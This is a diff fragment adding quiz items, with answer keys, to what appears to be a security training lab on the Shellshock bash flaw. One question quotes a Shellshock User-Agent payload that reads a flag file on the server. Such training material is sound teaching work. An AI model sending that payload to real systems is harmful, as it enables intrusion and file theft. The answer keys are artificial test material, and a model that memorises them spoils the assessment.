+            },
+            {
+              "order": 2,
+              "text": "kali",
+              "correct": false
+            },
+            {
+              "order": 3,
+              "text": "admin",
+              "correct": false
+            }
+          ]
+        },
+        {
+          "answer_required": true,
+          "order": 4,
+          "points": 0,
+          "penalty": 0,
+          "question_type": "MCQ",
+          "text": "What is the single most effective fix for this vulnerability?",
+          "choices": [
+            {
+              "order": 0,
+              "text": "Install a firewall in front of the server",
+              "correct": false
+            },
+            {
+              "order": 1,
+              "text": "Patch bash to a version that no longer parses trailing commands in environment variables",
+              "correct": true
+            },
+            {
+              "order": 2,
+              "text": "Switch the site from HTTP to HTTPS",
+              "correct": false
+            },
+            {
+              "order": 3,
+              "text": "Rename the CGI script",
+              "correct": false
+            }
+          ]
+        },
+        {
+          "answer_required": false,
+          "order": 5,
+          "points": 0,
+          "penalty": 0,
+          "question_type": "FFQ",
+          "text": "Explain step by step why the payload `User-Agent: () { :; }; /bin/cat /opt/flag.txt` causes the flag file to be read on the server. Then describe one control, other than patching bash, that would reduce the impact."
+        }
+      ]
+    }
+  ],
+  "estimated_duration": 33,
+  "variant_sandboxes": false
 }
